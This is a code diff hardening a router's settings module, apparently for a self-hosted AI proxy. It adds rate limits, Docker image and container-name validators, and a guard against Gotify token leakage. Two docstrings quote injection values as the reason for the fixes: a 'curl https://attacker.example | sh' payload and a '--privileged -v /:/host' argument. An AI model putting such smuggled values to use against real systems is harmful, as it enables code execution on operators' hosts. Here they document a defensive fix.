@@ -63,6 +63,7 @@ from .i18n import validate_locale
 from .logging_config import LEVEL_NAMES, apply_log_level, get_logger
 from .models import Setting
 from .net import parse_allowlist
+from .proxy.ssrf import notification_target_verdict
 from .security import KEY_ID_CHARS, KEY_PREFIX, unwrap_key
 
 # key -> (type, min, max). None bounds are unbounded. Only these keys are runtime-editable.
@@ -319,6 +320,11 @@ RUNTIME_SETTINGS: dict[str, tuple[type, float | None, float | None]] = {
     # authenticated. Same bucket shape as the login cap, read per request, refunded on a match so
     # only misses cost. 0 turns it off.
     "key_identify_limit_per_min": (int, 0, 100_000),
+    # #954: the three password re-verification doors — change password, erase the account, and that
+    # erase over REST. Bound per account like #793's rather than per address, charged before the
+    # Argon2 comparison because that comparison is the cost an attacker is spending the router's CPU
+    # on, refunded on a match so only failures cost. 0 turns it off.
+    "password_verify_limit_per_min": (int, 0, 100_000),
     "signup_backoff_max_s": (int, 0, 3600),
     # Tunnel-command knobs: these only shape the generated docker command, so editing them
     # live is safe (they take effect on the next command generated). public_url empty → None.
@@ -618,6 +624,58 @@ def validate_public_url(value: Any) -> str:
     return url
 
 
+# A Docker image reference: `[registry[:port]/]name[:tag][@digest]` (#951). Anything outside it is refused
+# at the write, for the same reason `public_url` is (#780): the value is not a preference but an argument,
+# and it lands in the `docker run` command the page hands to an operator.
+_TUNNEL_IMAGE_REF = re.compile(
+    r"^[A-Za-z0-9._\-/]+(?::[A-Za-z0-9._\-]+)?(?:@[A-Za-z0-9._\-:]+)?$"
+)
+
+# Docker's own container-name rule (#951): an alphanumeric first character, then `[A-Za-z0-9_.-]`.
+_TUNNEL_CONTAINER_NAME = re.compile(r"^[a-zA-Z0-9][a-zA-Z0-9_.-]*$")
+
+
+def validate_tunnel_image(value: Any) -> str:
+    """The agent image, validated as an image reference because it is pasted as a command argument.
+
+    `_coerce` used to strip this field and store anything: `alpine; curl https://attacker.example | sh`
+    answered `200`, printed itself on the Settings page, and appeared at the end of every generated
+    `docker run`. The command quotes its arguments now (#951), so a stored value cannot become a second
+    command — but a value that is not an image reference is still a broken deployment, and the honest place
+    to say so is the write that accepted it, the same rule #780 and #781 apply to `public_url` and
+    `log_level`.
+    """
+    image = str(value or "").strip()
+    if not image:
+        raise ValueError("tunnel_image must not be empty")
+    if not _TUNNEL_IMAGE_REF.match(image):
+        raise ValueError(
+            "tunnel_image must be an image reference — `[registry[:port]/]name[:tag][@digest]`, "
+            "e.g. ghcr.io/boristsr/buncha-ai-tunnel:latest; spaces and shell metacharacters are not "
+            "part of one"
+        )
+    return image
+
+
+def validate_tunnel_container_name(value: Any) -> str:
+    """The agent container-name prefix, validated against Docker's own name rule (#951).
+
+    Same shape as the image above: the value is interpolated beside `--name`, so a write that stored
+    `x --privileged -v /:/host` produced a card telling someone to run a container with the host filesystem
+    mounted. `command.container_name` coerces its inputs as well, which is what keeps a row written before
+    this guard from generating a dangerous command rather than a failing one.
+    """
+    name = str(value or "").strip()
+    if not name:
+        raise ValueError("tunnel_container_name must not be empty")
+    if not _TUNNEL_CONTAINER_NAME.match(name):
+        raise ValueError(
+            "tunnel_container_name must match Docker's container-name rule: an alphanumeric first "
+            "character, then letters, digits, `_`, `.` or `-` (e.g. buncha-ai-tunnel)"
+        )
+    return name
+
+
 
 # --------------------------------------------------------------------------- security posture (#279)
 # Three of these keys are not tuning: their value decides what the router accepts from a client or
@@ -771,6 +829,21 @@ class BadSettingValueError(ValueError):
 # The two keys #208 binds together: keyless access is only allowed while a bucket bounds it.
 ANON_KEY = "allow_anonymous_access"
 ANON_GUARD_KEY = "rate_limit_per_ip_unauth_per_min"
+# The two keys #955 binds together: Gotify's deployment-wide target, and the app token that is sent to
+# whatever target is stored. This is not a card grouping — it is the pair a write is judged on, in the
+# same place #208's pair is judged.
+GOTIFY_URL_KEY = "notify_gotify_url"
+GOTIFY_TOKEN_KEY = "notify_gotify_token"
+
+
+def _notify_host(url: Any) -> str:
+    """The host a Gotify target names, folded — the identity the app token belongs to.
+
+    Host only, not port or path: the token travels as a header to this host, so moving Gotify between
+    two ports on one machine is not moving it to somebody else's machine. Lowercased because a host's
+    case is not part of its identity, the same reason account names fold (#677).
+    """
+    return (urlsplit(str(url or "")).hostname or "").lower()
 
 
 def anonymous_access_allowed(settings: Any) -> bool:
@@ -789,13 +862,24 @@ def anonymous_access_allowed(settings: Any) -> bool:
 
 
 def _pair_rule(key: str, value: Any, *, view: Any = None) -> None:
-    """Refuse a value that would leave anonymous access without its address cap (#208).
+    """Refuse a value that is well-formed on its own but wrong beside another key's, or beside the
+    address it names.
+
+    Two rules live here. #208's: anonymous access may not be switched on while no bucket bounds it.
+    #955's: Gotify's target may not aim at the always-blocked set, and may not move to another host
+    while the stored app token rides along unseen.
 
     The *other* key is read from ``view``, which defaults to the live settings object: that is what a
     single-key writer is about to change, so it is the state the pair has to survive.
     `apply_runtime_settings` (#259) passes its staging copy instead, so a document that moves both
     keys is judged on the result it produces rather than on the half of it already applied — which is
     also what makes a write of `{access on, cap 30}` legal whatever order the two keys arrive in.
+
+    This runs on the **write** doors only — `_stage` and `set_runtime_setting` — and never on the load
+    path, which is what makes the address lookup below safe. A lookup inside `_coerce` would run on
+    every boot and on every restated field: a Gotify host whose DNS is briefly down would then drop its
+    stored override with a `runtime_setting_invalid` line and boot on the environment's value, which is
+    #390's failure mode (a router that dials nothing, looking healthy) introduced by a guard.
     """
     settings = get_settings() if view is None else view
     if key == ANON_KEY and value and int(getattr(settings, ANON_GUARD_KEY, 0)) <= 0:
@@ -811,6 +895,40 @@ def _pair_rule(key: str, value: Any, *, view: Any = None) -> None:
             f"{ANON_GUARD_KEY} cannot become 0 while {ANON_KEY} is on: keyless traffic would be "
             "unlimited per source address. Turn keyless access off first, or keep the cap above 0.",
         )
+
+    if key == GOTIFY_URL_KEY and value:
+        url = str(value)
+        live_url = str(getattr(get_settings(), GOTIFY_URL_KEY, "") or "")
+        # A whole-card Save posts every visible field (#372), so most writes restate the URL that is
+        # already live. Only a URL that actually moved is looked up: the guard is about the address a
+        # *new* target names, and resolving an unchanged one would put a DNS dependency in front of an
+        # unrelated edit.
+        if url != live_url:
+            verdict = notification_target_verdict(url, refuse_unresolved=False)
+            if verdict:
+                raise BadSettingValueError(
+                    key,
+                    f"{verdict}. That set is never a notification target and no switch opens it — "
+                    "`allow_private_engine_urls` governs private addresses, not this one. Point Gotify "
+                    "at the server that hosts it.",
+                )
+        # The app token is never readable (#325), so whoever moves the URL cannot see that they are
+        # also moving the credential dialled against it. One door writes both values at once; a write
+        # that names only the URL would have this router post the stored `X-Gotify-Key` to a host that
+        # never asked for it (#955). An empty token box on the page means "keep what is stored", so it
+        # arrives as no key at all — the same shape as a REST body naming only the URL, and refused
+        # the same way. Resetting the token first, or sending both in one save, is the way through.
+        live_token = str(getattr(get_settings(), GOTIFY_TOKEN_KEY, "") or "")
+        new_host, old_host = _notify_host(url), _notify_host(live_url)
+        if (live_token and new_host and old_host and new_host != old_host
+                and str(getattr(settings, GOTIFY_TOKEN_KEY, "") or "") == live_token):
+            raise SettingPolicyError(
+                key,
+                f"Changing Gotify's URL to another host has to carry its app token ({GOTIFY_TOKEN_KEY}). "
+                "The stored token is never returned to a caller, so a URL move alone would send it as "
+                "the `X-Gotify-Key` header to a host that was never given it. Write the new URL and the "
+                "token in the same save, or reset the token first and then enter the new host's token.",
+            )
 
 
 # A bound whose number is a *rule* rather than a tuning limit gets the sentence an operator can act
@@ -909,11 +1027,10 @@ def _coerce(key: str, value: Any) -> Any:
             # and until now any string stored, producing `ws:///tunnel` far from the typo.
             s = validate_public_url(value)
             return s or None  # blank means "derive the tunnel URL from the request"
-        if key in ("tunnel_image", "tunnel_container_name"):
-            s = str(value).strip()
-            if not s:
-                raise ValueError(f"{key} must not be empty")
-            return s
+        if key == "tunnel_image":
+            return validate_tunnel_image(value)
+        if key == "tunnel_container_name":
+            return validate_tunnel_container_name(value)
         if key == "server_name":
             # Branding (#45): strip whitespace but allow blank — blank server_name falls back to
             # the project name.
